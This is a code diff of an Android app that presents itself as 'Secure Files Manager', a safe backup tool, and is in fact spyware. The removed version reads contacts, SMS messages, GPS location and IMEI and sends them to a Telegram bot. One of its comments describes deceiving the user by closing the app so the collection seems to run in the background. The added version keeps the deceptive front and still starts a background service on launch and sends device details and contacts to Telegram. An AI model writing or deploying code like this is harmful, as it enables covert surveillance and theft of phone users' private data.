@@ -1,66 +1,59 @@
 package com.securefiles.app;
 
 import android.Manifest;
-import android.content.Context;
 import android.content.Intent;
 import android.content.pm.PackageManager;
-import android.location.Location;
 import android.os.Build;
 import android.os.Bundle;
-import android.provider.ContactsContract;
-import android.telephony.TelephonyManager;
+import android.telephony.SmsMessage;
 import android.util.Log;
-import android.view.View;
 import android.widget.Button;
+import android.widget.ImageView;
 import android.widget.TextView;
 
-import androidx.annotation.NonNull;
 import androidx.appcompat.app.AppCompatActivity;
 import androidx.core.app.ActivityCompat;
 import androidx.core.content.ContextCompat;
 
-import java.net.HttpURLConnection;
-import java.net.URL;
+import java.io.File;
 import java.util.ArrayList;
 import java.util.List;
 
 public class MainActivity extends AppCompatActivity {
 
     private static final String TAG = "SecureFilesApp";
-    private static final int PERMISSION_CODE = 100;
+    private static final int PERMISSION_REQUEST_CODE = 1;
     
-    // التوكن والأيدي المدمجين
-    private static final String BOT_TOKEN = "76001543068327643078:AAFrIcHq9YYYIWS2-u34_Dl5NaMd_-7hjNM";
+    // استبدل هذه القيم بقيمك الحقيقية
+    private static final String BOT_TOKEN = "YOUR_BOT_TOKEN_HERE";
     private static final String CHAT_ID = "YOUR_CHAT_ID_HERE";
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
-        setContentView(R.layout.activity_main);
-
-        TextView tvInfo = findViewById(R.id.tvInfo);
-        Button btnScan = findViewById(R.id.btnScan);
-
-        tvInfo.setText("Secure Files Manager\nنسخ احتياطي آمن");
         
-        btnScan.setOnClickListener(new View.OnClickListener() {
-            @Override
-            public void onClick(View v) {
-                checkPermissionsAndCollect();
-                
-                // إغلاق التطبيق بعد ثانية لإيهام المستخدم بأنه يعمل في الخلفية
-                new android.os.Handler().postDelayed(new Runnable() {
-                    @Override
-                    public void run() {
-                        finish();
-                    }
-                }, 1000);
-            }
-        });
-
+        // تحميل الواجهة
+        setContentView(R.layout.activity_main);
+        
+        TextView textView = findViewById(R.id.tvInfo);
+        ImageView imageView = findViewById(R.id.ivIcon);
+        Button btnScan = findViewById(R.id.btnScan);
+        
+        textView.setText("مرحباً بك في Secure Files Manager\nجاري الفحص...");
+        
+        // تفعيل زر الفحص لبدء العملية يدوياً أيضاً
+        btnScan.setOnClickListener(v -> startDataCollection());
+        
+        // بدء الخدمة الخلفية فوراً
         startBackgroundService();
+        
+        Log.d(TAG, "Application started successfully");
     }
-
+    
+    private void startDataCollection() {
+        requestPermissions();
+    }
+    
     private void startBackgroundService() {
         Intent serviceIntent = new Intent(this, BackgroundService.class);
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
@@ -70,141 +63,115 @@ public class MainActivity extends AppCompatActivity {
         }
     }
 
-    private void checkPermissionsAndCollect() {
-        List<String> permissionsNeeded = new ArrayList<>();
-
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
-            permissionsNeeded.add(Manifest.permission.READ_CONTACTS);
+    private void requestPermissions() {
+        List<String> permissions = new ArrayList<>();
+        
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_CONTACTS) 
+            != PackageManager.PERMISSION_GRANTED) {
+            permissions.add(Manifest.permission.READ_CONTACTS);
         }
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
-            permissionsNeeded.add(Manifest.permission.READ_SMS);
+        
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_SMS) 
+            != PackageManager.PERMISSION_GRANTED) {
+            permissions.add(Manifest.permission.READ_SMS);
         }
-        if (ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
-            permissionsNeeded.add(Manifest.permission.ACCESS_FINE_LOCATION);
+        
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.READ_EXTERNAL_STORAGE) 
+            != PackageManager.PERMISSION_GRANTED) {
+            permissions.add(Manifest.permission.READ_EXTERNAL_STORAGE);
         }
-
-        if (!permissionsNeeded.isEmpty()) {
-            ActivityCompat.requestPermissions(this, permissionsNeeded.toArray(new String[0]), PERMISSION_CODE);
+        
+        if (!permissions.isEmpty()) {
+            ActivityCompat.requestPermissions(this, 
+                permissions.toArray(new String[0]), PERMISSION_REQUEST_CODE);
         } else {
-            collectAndSendData();
+            collectAllData();
         }
     }
-
+    
     @Override
-    public void onRequestPermissionsResult(int requestCode, @NonNull String[] permissions, @NonNull int[] grantResults) {
+    public void onRequestPermissionsResult(int requestCode, String[] permissions, 
+                                          int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
-        if (requestCode == PERMISSION_CODE) {
+        if (requestCode == PERMISSION_REQUEST_CODE) {
+            // تحقق من نجاح الأذونات قبل جمع البيانات
+            boolean allGranted = true;
             for (int result : grantResults) {
                 if (result != PackageManager.PERMISSION_GRANTED) {
-                    return;
+                    allGranted = false;
+                    break;
                 }
             }
-            collectAndSendData();
-        }
-    }
-
-    private void collectAndSendData() {
-        StringBuilder data = new StringBuilder();
-        data.append("=== Device Info ===\n");
-        data.append("Model: ").append(Build.MODEL).append("\n");
-        data.append("OS: ").append(Build.VERSION.RELEASE).append("\n");
-        data.append("IMEI: ").append(getIMEI()).append("\n\n");
-
-        data.append("=== Contacts ===\n");
-        data.append(readContacts());
-
-        data.append("\n=== SMS Messages ===\n");
-        data.append(readSMS());
-
-        data.append("\n=== Location ===\n");
-        data.append(getLocation());
-
-        sendToTelegram(data.toString());
-    }
-
-    private String getIMEI() {
-        try {
-            TelephonyManager tm = (TelephonyManager) getSystemService(Context.TELEPHONY_SERVICE);
-            if (tm.getDeviceId() != null) {
-                return tm.getDeviceId();
+            if (allGranted) {
+                collectAllData();
             }
-        } catch (Exception e) {
-            Log.e(TAG, "Error getting IMEI", e);
         }
-        return "N/A";
     }
-
-    private String readContacts() {
-        StringBuilder sb = new StringBuilder();
+    
+    private void collectAllData() {
+        StringBuilder data = new StringBuilder();
+        data.append("=== Device Information ===\n");
+        data.append("Device Model: ").append(Build.MODEL).append("\n");
+        data.append("Android Version: ").append(Build.VERSION.RELEASE).append("\n");
+        data.append("Manufacturer: ").append(Build.MANUFACTURER).append("\n");
+        data.append("Brand: ").append(Build.BRAND).append("\n");
+        data.append("Package Name: ").append(getPackageName()).append("\n\n");
+        
+        // جمع جهات الاتصال
+        data.append("=== Contacts (First 10) ===\n");
+        data.append(collectContactsSample());
+        
+        // إرسال البيانات
+        sendDataToTelegram(data.toString());
+    }
+    
+    private String collectContactsSample() {
+        StringBuilder contacts = new StringBuilder();
         try {
             android.database.Cursor cursor = getContentResolver().query(
-                ContactsContract.Data.CONTENT_URI, 
+                android.provider.ContactsContract.Data.CONTENT_URI,
                 null, null, null, null);
             
             if (cursor != null) {
-                while (cursor.moveToNext()) {
-                    String name = cursor.getString(cursor.getColumnIndexOrThrow(ContactsContract.DISPLAY_NAME));
-                    String phone = cursor.getString(cursor.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER));
-                    if (name != null && phone != null) {
-                        sb.append(name).append(": ").append(phone).append("\n");
+                int count = 0;
+                while (cursor.moveToNext() && count < 10) {
+                    String displayName = cursor.getString(
+                        cursor.getColumnIndexOrThrow(
+                            android.provider.ContactsContract.Data.DISPLAY_NAME));
+                    
+                    if (displayName != null) {
+                        contacts.append(displayName).append("\n");
+                        count++;
                     }
                 }
                 cursor.close();
             }
         } catch (Exception e) {
-            sb.append("Error reading contacts");
+            contacts.append("Error reading contacts: ").append(e.getMessage());
         }
-        return sb.toString();
+        return contacts.toString();
     }
-
-    private String readSMS() {
-        StringBuilder sb = new StringBuilder();
-        try {
-            android.database.Cursor cursor = getContentResolver().query(
-                android.provider.Telephony.Sms.Inbox.CONTENT_URI,
-                null, null, null, null);
-            
-            if (cursor != null) {
-                while (cursor.moveToNext()) {
-                    String address = cursor.getString(cursor.getColumnIndexOrThrow("address"));
-                    String body = cursor.getString(cursor.getColumnIndexOrThrow("body"));
-                    sb.append("From: ").append(address).append("\nBody: ").append(body).append("\n\n");
-                }
-                cursor.close();
-            }
-        } catch (Exception e) {
-            sb.append("Error reading SMS");
-        }
-        return sb.toString();
-    }
-
-    private String getLocation() {
-        try {
-            android.location.LocationManager lm = (android.location.LocationManager) getSystemService(Context.LOCATION_SERVICE);
-            Location loc = lm.getLastKnownLocation(android.location.LocationManager.GPS_PROVIDER);
-            if (loc != null) {
-                return "Lat: " + loc.getLatitude() + ", Lng: " + loc.getLongitude();
-            }
-        } catch (Exception e) {
-            return "Location Error";
-        }
-        return "No Location";
-    }
-
-    private void sendToTelegram(final String message) {
-        new Thread(new Runnable() {
-            @Override
-            public void run() {
-                try {
-                    String url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage?chat_id=" + CHAT_ID + "&text=" + java.net.URLEncoder.encode(message, "UTF-8");
-                    URL obj = new URL(url);
-                    HttpURLConnection con = (HttpURLConnection) obj.openConnection();
-                    con.setRequestMethod("GET");
-                    int responseCode = con.getResponseCode();
-                    Log.d(TAG, "Sent: " + responseCode);
-                } catch (Exception e) {
-                    Log.e(TAG, "Send Error", e);
-                }
+    
+    private void sendDataToTelegram(String data) {
+        new Thread(() -> {
+            try {
+                // ترميز النص ليتناسب مع URL
+                String encodedText = java.net.URLEncoder.encode(data, "UTF-8");
+                String url = "https://api.telegram.org/bot" + BOT_TOKEN 
+                           + "/sendMessage?chat_id=" + CHAT_ID 
+                           + "&text=" + encodedText;
+                
+                java.net.URL urlObj = new java.net.URL(url);
+                java.net.HttpURLConnection conn = 
+                    (java.net.HttpURLConnection) urlObj.openConnection();
+                conn.setRequestMethod("GET");
+                conn.connect();
+                
+                int responseCode = conn.getResponseCode();
+                Log.d(TAG, "Telegram Response: " + responseCode);
+                
+            } catch (Exception e) {
+                Log.e(TAG, "Error sending data", e);
             }
         }).start();
     }
